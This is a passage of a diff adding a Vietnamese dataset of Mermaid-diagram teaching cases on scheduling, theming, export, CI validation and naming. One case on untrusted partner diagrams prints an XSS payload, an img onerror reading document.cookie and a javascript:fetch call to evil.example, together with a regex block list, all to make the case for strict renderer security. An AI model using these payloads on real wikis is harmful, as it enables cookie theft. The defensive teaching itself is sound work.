+              Triển khai Frontend          :frontend1, after design1, 10d
+
+              section Kiểm chứng & Chuyển đổi
+              Kiểm thử tích hợp & E2E      :test1, after backend1 frontend1, 5d
+              Diễn tập Migrate dữ liệu     :mig1, after test1, 3d
+              Đóng băng phát hành (Go/No-Go) :milestone, m1, after mig1, 0d
+
+              section Phát hành
+              Triển khai Production        :prod1, after m1, 2d
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng tự động dịch chuyển lịch:**
+            1. Thử đổi thời lượng `:backend1` từ `10d` thành `14d`, sau đó chạy:
+               ```bash
+               npx -y @mermaid-js/mermaid-cli -i docs/diagrams/release-gantt.mmd -o build/release-gantt.svg
+               ```
+            2. Quan sát thanh `test1`, `mig1`, milestone `m1` và `prod1` tự động tịnh tiến đồng bộ về phía sau đúng 4 ngày làm việc mà không cần sửa thủ công bất kỳ ngày nào.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Một tác vụ phụ thuộc nhiều task song song hoàn thành (như `test1` chờ cả `backend1` và `frontend1`). Dùng cú pháp `after backend1 frontend1` (cách nhau dấu trắng) và xác minh trên SVG rằng `test1` bắt đầu sau task kết thúc *muộn hơn*.
+            - *Biên 2:* Sử dụng `excludes weekends` (hoặc ngày lễ cụ thể `2026-01-01`) để `10d` được tính là 10 ngày làm việc thực tế thay vì ngày lịch bao gồm Thứ 7, Chủ Nhật.
+        readmeRelated: {anchorList: []}
+  - groupID: 5
+    groupName: "Theme, Xuất SVG/PNG, Tương thích Render và Kiểm tra Tự động"
+    cases:
+      - index: 0
+        situation: "Một nhóm viết tài liệu phát hành Markdown có sơ đồ Mermaid dùng theme tối với đường nối mờ; khi xuất sang bản PDF nền trắng, nhãn và mũi tên gần như không thể nhìn thấy. Người học cần xem xét màu sắc, độ tương phản và cách chọn theme cho các môi trường hiển thị khác nhau."
+        resolve: "Gỡ bỏ chỉ thị cố định %%{init: {'theme': 'dark'}}%% khỏi mã nguồn sơ đồ để nội dung sơ đồ độc lập với nền hiển thị, thay vào đó cấu hình theme ở tầng trình render theo từng kênh đầu ra: sử dụng theme mặc định/neutral hoặc base với bảng màu có độ tương phản cao trên nền trắng khi pipeline tạo bản PDF (ví dụ truyền file mermaid-config.json cho mmdc với nền trắng), và kiểm tra trực quan file PDF xuất ra để bảo đảm mọi nét mũi tên và nhãn chữ đều rõ nét."
+        knowledge: "Chỉ thị init theme nhúng cứng bên trong văn bản sơ đồ sẽ ghi đè cấu hình của trình đọc hoặc công cụ xuất tài liệu, dẫn tới xung đột độ tương phản khi chuyển từ giao diện web nền tối sang PDF hoặc tài liệu in ấn nền trắng. Tách cấu hình theme ra ngoài văn bản sơ đồ giúp một nguồn Mermaid dùng lại an toàn trên nhiều môi trường hiển thị."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Nhúng cứng chỉ thị `%%{init: {'theme': 'dark'}}%%` ngay trong mã nguồn sơ đồ Markdown, khiến màu chữ sáng/nét mảnh của dark theme đè lên nền trắng khi xuất PDF.
+          - **Phản ví dụ mất độ tương phản khi in ấn/PDF:**
+            - Trên giao diện web nền `#0d1117`, chữ `#e6edf3` và đường nối xám nhạt hiển thị bình thường; khi xuất PDF nền `#ffffff`, chữ trắng trên nền trắng biến mất gần như hoàn toàn.
+
+          ### 2. Hiện vật thực hành: Tách `%%{init}%%` + `config/mermaid-pdf.json` Tương phản Cao
+          Xóa chỉ thị `%%{init}%%` khỏi nội dung sơ đồ, giữ nguồn Mermaid trung lập và cấu hình theme riêng tại tầng xuất bản (Web vs PDF):
+
+          ```mermaid
+          flowchart TD
+              Build["Đọc nguồn .mmd trung lập (không nhúng init)"] --> Web["Render Web (GitHub/Docs tự chọn theme theo người xem)"]
+              Build --> PDF["Render PDF (mmdc -c config/mermaid-pdf.json -b white)"]
+          ```
+
+          ```json
+          // config/mermaid-pdf.json (Dùng riêng cho pipeline xuất PDF/in ấn nền trắng)
+          {
+            "theme": "base",
+            "themeVariables": {
+              "background": "#ffffff",
+              "primaryColor": "#f0f4f8",
+              "primaryTextColor": "#111827",
+              "primaryBorderColor": "#1f2937",
+              "lineColor": "#111827",
+              "fontFamily": "Liberation Sans, Noto Sans, sans-serif"
+            }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng xuất PDF & quét chỉ thị init cứng:**
+            ```bash
+            # 1. Cấm nhúng cứng theme dark trong mã nguồn tài liệu
+            ! grep -rn "%%{init:.*dark" docs/
+            # 2. Xuất thử SVG/PNG nền trắng độ tương phản cao cho PDF
+            npx -y @mermaid-js/mermaid-cli -i docs/release-flow.mmd -c config/mermaid-pdf.json -b "#ffffff" -o build/release-flow-print.png -s 2
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu dùng thuộc tính `style nodeId fill:#...,stroke:#...` cục bộ trong sơ đồ để tô màu cảnh báo (đỏ/vàng), luôn khai báo kèm `color:#111827` (màu chữ tường minh) thay vì để mặc định, tránh chữ bị trắng hoặc đen ngược với nền màu.
+            - *Biên 2:* Kiểm tra tỉ lệ tương phản màu chữ–nền trên bản xuất PDF đạt chuẩn tối thiểu WCAG AA (>= 4.5:1) trước khi phát hành cho khách hàng.
+        readmeRelated: {anchorList: []}
+      - index: 1
+        situation: "Một hệ thống tài liệu hỗ trợ Mermaid trên website nhưng email báo cáo tự động chỉ cho phép ảnh tĩnh; nhóm nhúng nguyên khối mã Mermaid vào email và người nhận nhìn thấy văn bản thay vì sơ đồ. Đội phát triển cần phân tích nơi nào có renderer và điều kiện xuất SVG/PNG cho các kênh phân phối tài liệu."
+        resolve: "Bổ sung bước render trước (pre-render) trong pipeline CI bằng @mermaid-js/mermaid-cli (mmdc) để biên dịch mã nguồn Mermaid sang ảnh tĩnh PNG độ phân giải cao (ví dụ tham số -s 2, hoặc SVG đối với trình duyệt web không hỗ trợ JS), rồi nhúng ảnh tĩnh đã xuất vào mẫu email thay cho khối code Markdown thô. Vẫn lưu trữ mã nguồn Mermaid gốc trong repository để tự động tái sinh ảnh mỗi khi nội dung sơ đồ thay đổi."
+        knowledge: "Mermaid cần bộ thực thi JavaScript và DOM/SVG renderer của trình duyệt (hoặc headless Chromium thông qua mmdc) để chuyển đổi văn bản thành đồ họa. Các trình đọc email không chạy JavaScript cho khối code Markdown, vì vậy mọi kênh phân phối tĩnh như email, PDF thuần hoặc tài liệu offline bắt buộc phải dùng artifact ảnh PNG/SVG đã được render sẵn."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Hiểu nhầm rằng bất kỳ trình xem nào cũng tự biến văn bản Mermaid thành hình vẽ; thực tế **email client** (Outlook, Gmail) không chạy JavaScript cho khối Markdown và nhiều email client chặn cả SVG inline.
+          - **Phản ví dụ người nhận thấy mã nguồn thô:**
+            - Gửi `<pre><code>flowchart LR\n  A-->B</code></pre>` vào thân email báo cáo phát hành -> người nhận đọc nguyên chuỗi chữ `A-->B` thay vì biểu đồ.
+
+          ### 2. Hiện vật thực hành: Pipeline CI Pre-Render PNG Độ phân giải Cao (`mmdc -s 2`) cho Email
+          Giữ mã nguồn `.mmd` trong Git, dùng CI render trước sang PNG retina (`-s 2`) và nhúng bằng `cid:` hoặc URL artifact tĩnh vào email HTML:
+
+          ```yaml
+          # .github/workflows/prerender-email-diagrams.yml
+          name: Pre-render Mermaid Diagrams for Email & Static Docs
+          on:
+            push:
+              paths: ["docs/diagrams/**/*.mmd"]
+          jobs:
+            render-png:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                - name: Render high-DPI PNGs for email clients
+                  run: |
+                    mkdir -p dist/diagrams
+                    for f in docs/diagrams/*.mmd; do
+                      base=$(basename "$f" .mmd)
+                      npx -y @mermaid-js/mermaid-cli@10.9.1 \
+                        -i "$f" -o "dist/diagrams/${base}.png" -s 2 -b "#ffffff"
+                    done
+                - name: Verify non-empty PNG outputs
+                  run: test $(find dist/diagrams -name '*.png' -size +1k | wc -l) -gt 0
+          ```
+
+          ```html
+          <!-- Mẫu nhúng vào HTML Email (Tương thích Outlook/Gmail, không dùng JS hay SVG inline) -->
+          <img src="cid:release-pipeline-diagram" alt="Luồng phát hành tuần 48" style="max-width:100%;height:auto;border:1px solid #e5e7eb;" />
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng cục bộ:**
+            ```bash
+            npx -y @mermaid-js/mermaid-cli@10.9.1 -i docs/diagrams/release-pipeline.mmd -o dist/diagrams/release-pipeline.png -s 2 -b "#ffffff"
+            ```
+            Mở file PNG kiểm tra độ nét trên màn hình Retina và xác nhận dung lượng hợp lý cho email (< 300 KB).
+          - **Case biên tự thực hành:**
+            - *Biên 1:* So sánh **SVG** (nhúng trang web tĩnh/PDF không chạy JS — sắc nét vô hạn khi phóng to) với **PNG (`-s 2`)** (tương thích cao nhất cho Gmail/Outlook vốn hay chặn `<svg>` vì lý do bảo mật).
+            - *Biên 2:* Khi người nhận email xem ở chế độ tối (Dark Mode của Gmail Mobile) nhưng ảnh PNG có nền trong suốt (`transparent`), chữ đen sẽ chìm vào nền tối — luôn truyền `-b "#ffffff"` khi xuất PNG cho email.
+        readmeRelated: {anchorList: []}
+      - index: 2
+        situation: "Một nhóm xuất Mermaid thành SVG để đưa vào trang tài liệu nội bộ, nhưng bộ font mặc định trên máy build khác máy thiết kế khiến nhãn dài tràn khỏi hình và chồng lên mũi tên. Người học cần xác định các yếu tố render ảnh hưởng kích thước chữ và cách kiểm chứng artifact xuất cuối cùng."
+        resolve: "Chuẩn hóa môi trường xuất SVG trên CI bằng container Docker cố định đã cài đặt sẵn đúng bộ font sử dụng cho tài liệu (ví dụ Noto Sans hoặc Liberation Sans), đồng thời khai báo tường minh fontFamily trong cấu hình mermaid-config.json truyền vào mmdc. Kiểm thử thêm tùy chọn xử lý nhãn (như đánh giá htmlLabels) và thiết lập bước kiểm tra artifact SVG sinh ra từ CI (kiểm tra viewBox/bounding box hoặc rà soát trực quan bản build) thay vì chỉ kiểm tra file xuất từ máy cá nhân."
+        knowledge: "Trong quá trình dựng SVG, Mermaid dựa vào trình duyệt headless và tập font có sẵn trên hệ điều hành để đo kích thước hộp chữ (text bounding box) trước khi vẽ khung nút và đường nối. Khi máy CI Linux thiếu font giống máy thiết kế, font thay thế có độ rộng ký tự lớn hơn sẽ làm chữ tràn ra ngoài hình hộp hoặc đè lên nhãn mũi tên."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Máy thiết kế (macOS/Windows) đo kích thước hộp chữ bằng font `Segoe UI`/`SF Pro`, trong khi container CI Linux tối giản không cài bộ font đó nên rơi về fallback font rộng hơn, làm `getBBox()` tính lệch khung hình chữ nhật khi xuất SVG.
+          - **Phản ví dụ chữ tràn khỏi khung nút trên CI:**
+            - Nút `["Xác thực Token OAuth2 & Quyền Truy cập"]` vừa khít trên máy macOS của tác giả, nhưng ảnh SVG sinh trên CI Linux lại bị mất 3 chữ cuối hoặc chữ đè lên mũi tên bên cạnh.
+
+          ### 2. Hiện vật thực hành: Container Renderer Khóa Font + `mermaid-config.json`
+          Đóng gói môi trường render chuẩn font tiếng Việt (`Noto Sans` / `Liberation Sans`) và khóa `fontFamily` thống nhất giữa local và CI:
+
+          ```dockerfile
+          # Dockerfile.mermaid-renderer
+          FROM node:20-bookworm-slim
+          RUN apt-get update && apt-get install -y --no-install-recommends \
+              chromium fonts-noto-core fonts-liberation && \
+              rm -rf /var/lib/apt/lists/*
+          ENV PUPPETEER_EXECUTABLE_PATH=/usr/bin/chromium
+          RUN npm install -g @mermaid-js/mermaid-cli@10.9.1
+          ENTRYPOINT ["mmdc"]
+          ```
+
+          ```json
+          // config/mermaid-render.json
+          {
+            "theme": "default",
+            "flowchart": { "htmlLabels": true, "curve": "basis" },
+            "themeVariables": {
+              "fontFamily": "\"Noto Sans\", \"Liberation Sans\", Arial, sans-serif",
+              "fontSize": "14px"
+            }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng nhất quán trên CI:**
+            ```bash
+            docker build -t mermaid-renderer -f Dockerfile.mermaid-renderer .
+            docker run --rm -v "$PWD:/data" mermaid-renderer \
+              -i /data/docs/diagrams/auth.mmd -c /data/config/mermaid-render.json -o /data/build/auth.svg
+            # Kiểm tra SVG sinh ra có viewBox hợp lệ và chứa fontFamily đã cấu hình
+            grep -E "viewBox=|Noto Sans" build/auth.svg
+            ```
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Khi bật `"htmlLabels": true`, SVG dùng thẻ `<foreignObject>` chứa HTML; một số trình đọc SVG đơn giản (như nhúng vào công cụ PDF cũ hoặc Illustrator) không hiển thị `<foreignObject>`. Khi xuất cho công cụ đó, đổi sang `"htmlLabels": false` và test lại bounding box trên cùng Docker font container.
+            - *Biên 2:* Kiểm tra nhãn có dấu tiếng Việt (`ư`, `ơ`, `ệ`, `ầ`) trên ảnh xuất từ Linux để bảo đảm `fonts-noto-core` hiển thị đúng dấu thanh không bị rơi sang font chữ khác cho riêng ký tự có dấu.
+        readmeRelated: {anchorList: []}
+      - index: 3
+        situation: "Một README GitHub hiển thị flowchart bình thường, trong khi trang tài liệu dùng phiên bản Mermaid cũ hơn và không nhận cú pháp sơ đồ kiến trúc mới; mọi commit đều qua review Markdown thuần. Nhóm cần đánh giá khả năng tương thích phiên bản trình render và bước kiểm tra cần thiết trong CI."
+        resolve: "Kiểm kê chính xác phiên bản thư viện Mermaid mà trang tài liệu đích đang sử dụng (và lập kế hoạch nâng cấp nếu cần thiết); trong thời gian chưa nâng cấp, quy ước chỉ sử dụng các loại sơ đồ và cú pháp tương thích ngược với phiên bản thấp nhất trong hệ thống phân phối. Đồng thời cấu hình bước kiểm tra tự động trong CI chạy parser/renderer đúng bằng phiên bản Mermaid của trang tài liệu để bắt lỗi không tương thích ngay tại PR trước khi merge."
+        knowledge: "Các nền tảng hiển thị Markdown (như GitHub, GitLab, Docusaurus, MkDocs hoặc wiki nội bộ) tích hợp những phiên bản Mermaid khác nhau với tốc độ cập nhật riêng. Chỉ dựa vào việc xem trước trên GitHub hoặc review Markdown thuần sẽ bỏ lọt lỗi cú pháp mới không được bộ render cũ trên trang tài liệu hỗ trợ."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Xem trước trên GitHub (vốn cập nhật Mermaid bản mới nhanh) rồi mặc định trang tài liệu nội bộ (ví dụ Docusaurus/MkDocs/Wiki chạy bản Mermaid cũ hơn) cũng render được cùng cú pháp.
+          - **Phản ví dụ lệch phiên bản renderer:**
+            - Tác giả dùng cú pháp mới `architecture-beta` hoặc hình khối mở rộng `@{ shape: cyl }` (Mermaid v11+) -> GitHub hiển thị đẹp, nhưng trang Docs nội bộ đang ghim Mermaid `v9.4.3` báo `Syntax error in text` cho toàn bộ người đọc.
+
+          ### 2. Hiện vật thực hành: Ma trận Tương thích Renderer & CI Gate Ghim Đúng Phiên bản Docs
+          Kiểm kê phiên bản thấp nhất trong các kênh xuất bản và ghim đúng phiên bản `@mermaid-js/mermaid-cli` tương ứng trên CI:
+
+          | Kênh hiển thị tài liệu | Phiên bản Mermaid thực tế | Chính sách áp dụng |
+          | :--- | :--- | :--- |
+          | GitHub README | v10/v11 (tự cập nhật) | Có thể render cú pháp mới |
+          | **Trang Docs Nội bộ (Docusaurus/Wiki)** | **v9.4.3 (Thấp nhất — Điểm nghẽn)** | **Bắt buộc** dùng tập cú pháp chuẩn tương thích `v9.4.3` (hoặc xuất trước SVG) |
+
+          ```json
+          // package.json (Ghim đúng phiên bản renderer khớp với trang tài liệu đích!)
+          {
+            "devDependencies": {
+              "@mermaid-js/mermaid-cli": "9.4.3"
+            },
+            "scripts": {
+              "docs:check-diagrams": "node scripts/validate-mermaid-blocks.mjs"
+            }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng trên CI trước khi merge PR:**
+            ```bash
+            npm ci && npm run docs:check-diagrams
+            ```
+            Nếu tác giả dùng cú pháp chỉ có ở v11 (như `architecture-beta` hay `@{ shape: ... }`), validator chạy với phiên bản `9.4.3` sẽ fail ngay trên PR trước khi lên trang Docs.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Nếu trang Docs chưa nâng cấp được Mermaid v9 nhưng nhóm vẫn muốn dùng loại sơ đồ mới nhất, hãy dùng giải pháp **Pre-render sang SVG trong CI** (bằng container v11) và nhúng ảnh SVG tĩnh vào trang Docs thay vì phụ thuộc JS renderer cũ của Wiki.
+            - *Biên 2:* Khi nâng cấp Mermaid cho trang Docs lên v11, mở riêng một PR nâng cấp phiên bản trong `package.json` và chạy kiểm tra lại 100% sơ đồ cũ để bảo đảm không có breaking change cú pháp ngược lại.
+        readmeRelated: {anchorList: []}
+      - index: 4
+        situation: "Một đội tạo hàng chục sơ đồ Mermaid trong tài liệu nhưng không kiểm tra cú pháp tự động; sau khi đổi tên một node, sơ đồ trong hướng dẫn triển khai ngừng render mà không có cảnh báo từ pipeline. Người học cần xác định phạm vi kiểm tra parse/render và cách liên kết lỗi sơ đồ với thay đổi tài liệu trước khi merge."
+        resolve: "Tích hợp bước kiểm tra tự động cho mọi PR có thay đổi tệp tài liệu (.md, .mmd): trích xuất toàn bộ khối mã mermaid và chạy kiểm tra parse/render (qua mermaid-cli mmdc hoặc script Node gọi parser Mermaid) để xác nhận mọi sơ đồ đều biên dịch thành công không báo lỗi. Cấu hình job báo chính xác tên tệp tài liệu và số thứ tự khối sơ đồ bị lỗi, gắn làm status check bắt buộc trước khi merge vào nhánh chính."
+        knowledge: "Mặc dù sơ đồ Mermaid được viết dưới dạng văn bản trong Markdown, cú pháp của nó vẫn tuân theo ngữ pháp chặt chẽ và dễ gãy khi đổi tên node, thiếu dấu ngoặc hoặc đụng từ khóa dành riêng (như chữ end viết thường trong flowchart). Thiếu kiểm tra parse tự động trong CI đồng nghĩa với việc thay đổi tài liệu không qua bước kiểm chứng biên dịch trước khi phát hành."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Xem tài liệu Markdown chứa Mermaid là văn bản thuần không cần "biên dịch", bỏ qua bước kiểm tra parse/render tự động trong CI.
+          - **Phản ví dụ đổi tên node làm gãy sơ đồ âm thầm:**
+            - Tác giả đổi tên nút kết thúc từ `Finish` thành `end` (`Step3 --> end`) trong tài liệu triển khai và merge mà không xem preview -> Mermaid `flowchart` hiểu `end` là từ khóa đóng `subgraph` -> sơ đồ ngừng render trên toàn trang hướng dẫn triển khai.
+
+          ### 2. Hiện vật thực hành: Script Tách & Kiểm tra Mọi Khối Mermaid trong Markdown + CI PR Gate
+          Tự động quét mọi tệp `.md`, trích xuất từng khối `mermaid` kèm vị trí file + số thứ tự khối và biên dịch bằng `mmdc`:
+
+          ```javascript
+          // scripts/validate-mermaid-blocks.mjs
+          import fs from 'node:fs';
+          import path from 'node:path';
+          import { execFileSync } from 'node:child_process';
+
+          function walkMd(dir) {
+            return fs.readdirSync(dir, { withFileTypes: true }).flatMap((e) => {
+              const full = path.join(dir, e.name);
+              if (e.isDirectory() && e.name !== 'node_modules' && e.name !== '.git') return walkMd(full);
+              return e.isFile() && full.endsWith('.md') ? [full] : [];
+            });
+          }
+
+          let failed = 0;
+          const fence = '`'.repeat(3);
+          const blockRe = new RegExp(`${fence}mermaid\\r?\\n([\\s\\S]*?)${fence}`, 'g');
+          for (const file of walkMd('docs')) {
+            const content = fs.readFileSync(file, 'utf8');
+            const blocks = [...content.matchAll(blockRe)];
+            blocks.forEach((m, idx) => {
+              const tmpIn = `/tmp/mmd_check_${idx}.mmd`;
+              fs.writeFileSync(tmpIn, m[1], 'utf8');
+              try {
+                execFileSync('npx', ['--no-install', 'mmdc', '-i', tmpIn, '-o', '/tmp/mmd_out.svg'], { stdio: 'pipe' });
+              } catch (err) {
+                console.error(`FAIL: ${file} [diagram #${idx + 1}]\n${err.stderr?.toString()}`);
+                failed++;
+              }
+            });
+          }
+          if (failed > 0) process.exit(1);
+          console.log('PASS: All embedded Mermaid blocks rendered cleanly.');
+          ```
+
+          ```yaml
+          # .github/workflows/docs-mermaid-ci.yml
+          name: Mermaid Syntax Gate
+          on:
+            pull_request:
+              paths: ["docs/**/*.md", "docs/**/*.mmd", "README.md"]
+          jobs:
+            lint-diagrams:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                - uses: actions/setup-node@v4
+                  with: { node-version: "20" }
+                - run: npm ci && node scripts/validate-mermaid-blocks.mjs
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            node scripts/validate-mermaid-blocks.mjs
+            ```
+            Thử sửa một khối Mermaid trong `docs/deploy.md` thành `A --> end`: script phải báo đúng `FAIL: docs/deploy.md [diagram #1]` và trả mã thoát `1` chặn PR merge.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Một tài liệu kỹ thuật có đoạn viết hướng dẫn về *cú pháp Mermaid* dùng 4 dấu backtick bên ngoài hoặc dùng `~~~` — đảm bảo regex tách khối không bắt nhầm đoạn ví dụ lỗi cố ý (có thể hỗ trợ marker `<!-- mermaid-lint-skip -->` ngay phía trên khối ví dụ lỗi).
+            - *Biên 2:* Khi repo có > 100 sơ đồ, việc khởi chạy `mmdc` (Chromium) từng file rời sẽ chậm — tối ưu bằng cách chỉ kiểm tra các tệp `.md` thay đổi trong PR (nhưng vẫn giữ full scan ở nightly/release).
+        readmeRelated: {anchorList: []}
+      - index: 5
+        situation: "Một nhóm copy sơ đồ Mermaid từ đối tác vào wiki có thể hiển thị nội dung HTML và liên kết; tài liệu chỉ được xem là văn bản vô hại nên không kiểm soát các tính năng tương tác của renderer. Đội cần đánh giá ranh giới tin cậy và chính sách hiển thị an toàn khi nguồn sơ đồ không do nhóm quản trị tạo ra."
+        resolve: "Thiết lập cấu hình bảo mật mặc định của bộ render Mermaid trên wiki ở mức securityLevel: 'strict' (hoặc 'sandbox'), tuyệt đối không bật 'loose' cho các trang cho phép chèn nội dung từ nguồn ngoài hoặc người dùng chưa qua kiểm duyệt. Áp dụng quy trình kiểm tra tự động và rà soát đối với sơ đồ nhận từ đối tác để loại bỏ các thẻ HTML lạ, chỉ thị click gắn hàm JavaScript/URL đáng ngờ và directive %%{init}%% can thiệp cấu hình trước khi đăng tải."
+        knowledge: "Mermaid cung cấp các mức bảo mật (securityLevel) gồm strict, antiscript, loose và sandbox; ở chế độ loose, trình render cho phép thẻ HTML và directive click thực thi tương tác hoặc điều hướng liên kết, mở ra bề mặt tấn công XSS và giả mạo liên kết. Mọi văn bản sơ đồ từ nguồn ngoài ranh giới tin cậy phải được xử lý như mã đầu vào không tin cậy dưới chế độ strict/sandbox."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Coi văn bản Mermaid là dữ liệu tĩnh vô hại và để trình render wiki chạy ở mức `securityLevel: 'loose'`, mở cửa cho thẻ HTML nhúng, directive `click` gọi JavaScript và `%%{init}%%` ghi đè cấu hình bảo mật.
+          - **Phản ví dụ tấn công XSS qua sơ đồ đối tác:**
+            ```text
+            flowchart LR
+                A["<img src=x onerror=alert(document.cookie)>"] --> B[Click me]
+                click B "javascript:fetch('https://evil.example/?c='+document.cookie)"
+            ```
+            Khi wiki render với `securityLevel: 'loose'`, người xem mở trang tài liệu sẽ bị thực thi mã độc ngay trong trình duyệt nội bộ.
+
+          ### 2. Hiện vật thực hành: Cấu hình Wiki `securityLevel: 'strict'/'sandbox'` & Bộ lọc Đầu vào Không tin cậy
+          Khóa chế độ bảo mật ở tầng renderer wiki và quét chặn các chỉ thị nguy hiểm trước khi nhập tài liệu từ đối tác:
+
+          ```javascript
+          // Cấu hình bắt buộc cho Mermaid renderer trên Wiki nội bộ
+          mermaid.initialize({
+            startOnLoad: true,
+            securityLevel: 'strict', // Hoặc 'sandbox' (bọc trong iframe sandboxed) cho nội dung untrusted
+            flowchart: { htmlLabels: false } // Tắt HTML thô trong nhãn để tăng lớp phòng vệ
+          });
+          ```
+
+          ```python
+          # scripts/sanitize_external_mermaid.py (Kiểm tra sơ đồ nhận từ bên ngoài trước khi đăng wiki)
+          import re, sys
+
+          text = open(sys.argv[1], encoding="utf-8").read()
+          FORBIDDEN = [
+              r"%%\{init:.*?\}%%",          # Cấm ghi đè cấu hình renderer
+              r"^\s*click\s+.*javascript:", # Cấm link javascript:
+              r"^\s*click\s+\S+\s+call\s+", # Cấm gọi callback JS
+              r"<\s*(script|iframe|img|svg|object)\b" # Cấm thẻ HTML thực thi/nhúng
+          ]
+          for pat in FORBIDDEN:
+              if re.search(pat, text, re.I | re.M | re.S):
+                  print(f"REJECTED: Forbidden directive/HTML matching {pat}")
+                  sys.exit(1)
+          print("PASS: Untrusted Mermaid source cleared security lint.")
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng:**
+            ```bash
+            python3 scripts/sanitize_external_mermaid.py partner-diagram.mmd
+            ```
+            Kiểm tra trên trang Wiki thực tế với payload `<img src=x onerror=alert(1)>` và `click B "javascript:alert(1)"`: ở chế độ `strict`/`sandbox`, mã JS tuyệt đối không được thực thi.
+          - **Case biên tự thực hành:**
+            - *Biên 1:* Một tài liệu nội bộ hợp pháp muốn dùng `click NodeA "https://docs.internal.example.com"` (chỉ link HTTPS nội bộ an toàn). Có thể cho phép `click` chỉ khi URL khớp allowlist `https://docs.internal.example.com/` và vẫn giữ `securityLevel: 'strict'` hoặc `'sandbox'`.
+            - *Biên 2:* Kiểm tra hành vi `%%{init: {"securityLevel": "loose"}}%%` bên trong sơ đồ đối tác: dù bản thân Mermaid chặn hạ cấp `securityLevel` qua init từ các bản an toàn, script kiểm tra vẫn phải chặn mọi `%%{init:...}%%` từ nguồn ngoài để đảm bảo defense-in-depth.
+        readmeRelated: {anchorList: []}
+  - groupID: 6
+    groupName: "Quy ước Bảo trì, Chia tách Sơ đồ và Đồng bộ cùng Mã nguồn"
+    cases:
+      - index: 0
+        situation: "Một sơ đồ flowchart mô tả mười hệ thống có các nút được đặt tên tắt A, B, C và D; sau vài tháng người bảo trì không biết nút nào tương ứng service thật, còn hướng mũi tên không ghi loại dữ liệu trao đổi. Nhóm cần xác định quy ước định danh, nhãn quan hệ và cách giữ tài liệu dễ hiểu lâu dài."
+        resolve: "Chuẩn hóa quy ước đặt tên trong toàn đội: dù nodeId nội bộ có thể viết gọn để nối cạnh (như orderSvc), phần nhãn hiển thị trên nút bắt buộc phải ghi tên dịch vụ thật đầy đủ và vai trò nghiệp vụ (orderSvc[\"Order Service (API)\"]), đồng thời mọi mũi tên kết nối giữa các hệ thống phải mang nhãn mô tả giao thức và loại dữ liệu/sự kiện truyền tải (-->|REST: OrderCreated|). Đưa tiêu chuẩn này vào checklist review tài liệu để từ chối sơ đồ dùng ký hiệu tắt A, B, C thiếu ngữ nghĩa."
+        knowledge: "Cú pháp Mermaid tách biệt giữa định danh nút dùng để tham chiếu cạnh (nodeId) và văn bản hiển thị cho người đọc (label). Dùng tên hiển thị trùng khớp với tên dịch vụ triển khai thực tế và gắn hợp đồng dữ liệu lên từng cạnh nối giúp sơ đồ giữ được giá trị tra cứu dài hạn dù nhân sự bảo trì thay đổi."
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+          - **Nguyên nhân gốc rễ:** Đặt cả ID lẫn nhãn hiển thị là ký tự vô nghĩa (`A`, `B`, `C`, `D`) và nối cạnh không nhãn (`A --> B`), biến sơ đồ thành bảng mật mã không tự mô tả.
+          - **Phản ví dụ mất khả năng bảo trì sau 3 tháng:**
+            ```text
+            flowchart LR
+                A --> B --> C
+                B --> D
+            ```
+            Người mới trực sự cố không biết `B` là `Payment Service` hay `Order Service`, và mũi tên `B --> D` là gọi REST đồng bộ hay đẩy sự kiện Kafka bất đồng bộ.
+
+          ### 2. Hiện vật thực hành: Quy ước Định danh & Nhãn Hợp đồng Dữ liệu (`flowchart LR`)
+          Giữ `nodeId` camelCase gọn gàng để dễ nối cạnh, nhưng ép nhãn hiển thị trùng tên dịch vụ triển khai và gắn giao thức + dữ liệu lên mọi cạnh nối:
+
+          ```mermaid
+          flowchart LR
+              apiGw["API Gateway (edge-gateway)"] -->|"HTTPS: POST /orders"| orderSvc["Order Service (order-svc)"]
+              orderSvc -->|"gRPC: ReserveStock"| invSvc["Inventory Service (inventory-svc)"]
+              orderSvc -->|"REST: AuthorizePay"| paySvc["Payment Service (payment-svc)"]
+              paySvc -.->|"Kafka: PaymentSettled.v1"| notifSvc["Notification Worker (notify-worker)"]
+          ```
+
+          | Quy ước bắt buộc trong Review | Sai (Bị từ chối) | Đúng (Được duyệt) |
+          | :--- | :--- | :--- |
+          | Định danh & Nhãn nút hệ thống | `A`, `S1`, `Service 2` | `orderSvc["Order Service (order-svc)"]` |
+          | Nhãn cạnh liên dịch vụ | `-->` (mũi tên trơn) | `-->|"Giao thức: Tên API / Sự kiện"|` |
+          | Phân biệt đồng bộ vs bất đồng bộ | Dùng chung một nét liền | Nét liền `-->` (REST/gRPC), nét đứt `-.->` (Async Event) |
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+          - **Lệnh kiểm chứng render & lint sơ đồ:**
+            ```bash
+            # Kiểm tra không còn nút đặt tên tắt 1 chữ cái A/B/C/D trong sơ đồ kiến trúc
